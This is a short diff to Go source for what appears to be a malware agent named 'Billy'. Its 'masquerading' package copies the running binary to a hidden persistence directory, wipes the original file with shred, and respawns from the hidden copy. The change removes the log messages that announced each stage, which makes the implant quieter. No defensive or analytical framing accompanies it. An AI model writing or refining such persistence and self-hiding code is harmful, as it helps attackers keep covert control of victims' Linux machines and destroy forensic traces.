@@ -4,9 +4,7 @@
 package masquerading
 
 import (
-	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
-	"fmt"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -21,8 +19,6 @@ func newMasquerading() Masquerading {
 }
 
 func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
-	logger.Info("[*] Stage 2: Migrating to persistent location")
-
 	err := os.MkdirAll(constants.PersistenceDir_Linux, 0700)
 	if err != nil {
 		return err
@@ -55,9 +51,6 @@ func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
 		exec.Command("shred", "-u", "-z", originalPath).Run()
 		os.Remove(originalPath)
 	}
-
-	logger.Info(fmt.Sprintf("[+] Copied to: %s\n", constants.HiddenPath_Linux))
-	logger.Info("[*] Respawning from new location...")
 
 	cmd := exec.Command(constants.HiddenPath_Linux)
 	cmd.Stdin = nil
